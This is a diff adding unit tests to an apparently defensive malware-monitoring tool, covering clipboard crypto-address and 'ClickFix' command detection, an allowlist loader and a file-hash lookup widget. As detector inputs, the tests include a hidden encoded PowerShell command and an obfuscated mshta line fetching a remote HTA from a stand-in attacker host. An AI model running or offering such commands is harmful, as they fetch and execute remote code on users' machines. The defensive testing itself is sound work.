@@ -859,6 +859,80 @@ class VoidBoxTestSuite(unittest.TestCase):
             win.close()
             app.processEvents()
 
+    def test_clipboard_crypto_and_clickfix_detection(self) -> None:
+        from voidbox.monitors.clipboard_monitor import (
+            detect_clickfix_clipboard_cmd,
+            detect_crypto_addresses,
+        )
+
+        btc = "bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t4"
+        eth = "0x742d35Cc6634C0532925a3b844Bc454e4438f44e"
+        found = detect_crypto_addresses(f"Send to {btc} or {eth}")
+        coins = {c for c, _ in found}
+        self.assertIn("BTC_BECH32", coins)
+        self.assertIn("ETH", coins)
+        self.assertEqual(detect_crypto_addresses("plain normal text"), [])
+
+        self.assertIsNotNone(
+            detect_clickfix_clipboard_cmd("powershell -w hidden -enc SQBFAFgA && echo done")
+        )
+        self.assertIsNotNone(
+            detect_clickfix_clipboard_cmd("ms^hta https://evil.example/a.hta")
+        )
+        self.assertIsNone(detect_clickfix_clipboard_cmd("https://github.com/ParityLock/VoidBox"))
+
+        bus = EventBus()
+        engine = HeuristicEngine(bus)
+        engine.set_initial_running_good(0.0)
+        ev = bus.emit(
+            EventCategory.EVASION,
+            Severity.CRITICAL,
+            "CLIPBOARD_CRYPTO_SWAP",
+            "Crypto clipboard hijack detected (ETH -> ETH)",
+            pid=4321,
+            process_name="clipper.exe",
+        )
+        engine.evaluate_event(ev)
+        hits = {h.rule_id for h in engine.get_hits()}
+        self.assertIn("DANG_CLIPBOARD_CRYPTO_HIJACK", hits)
+        self.assertEqual(engine.get_status(), VerdictStatus.DANGEROUS)
+
+    def test_baseline_allowlist_loader(self) -> None:
+        from voidbox.core.allowlist import load_baseline_allowlist
+
+        al = load_baseline_allowlist()
+        self.assertTrue(al.is_benign_process("svchost.exe"))
+        self.assertTrue(al.is_ignored_file(r"C:\proj\__pycache__\foo.pyc"))
+        self.assertTrue(al.is_ignored_domain("download.windowsupdate.com"))
+        self.assertFalse(al.is_ignored_domain("evil-c2.example.org"))
+
+    def test_vt_mini_widget_file_filter_and_hash(self) -> None:
+        from voidbox.gui.vt_widget import (
+            build_lookup_urls,
+            compute_file_sha256,
+            filter_target_files,
+        )
+
+        base = Path(self._temp_dir.name) / "vt_test"
+        sub_dir = base / "folder_should_be_ignored"
+        sub_dir.mkdir(parents=True, exist_ok=True)
+        raw_inputs = [str(sub_dir)]
+        for i in range(7):
+            fp = base / f"sample_{i}.bin"
+            fp.write_bytes(f"voidbox_payload_{i}".encode("ascii"))
+            raw_inputs.append(str(fp))
+
+        filtered = filter_target_files(raw_inputs, max_files=5)
+        self.assertEqual(len(filtered), 5)
+        self.assertTrue(all(p.is_file() for p in filtered))
+
+        sha = compute_file_sha256(filtered[0])
+        self.assertEqual(len(sha), 64)
+        urls = build_lookup_urls(sha)
+        self.assertIn(sha, urls["virustotal"])
+        self.assertIn(sha, urls["malwarebazaar"])
+        self.assertIn(sha, urls["hybrid_analysis"])
+
 
 if __name__ == "__main__":
     unittest.main()
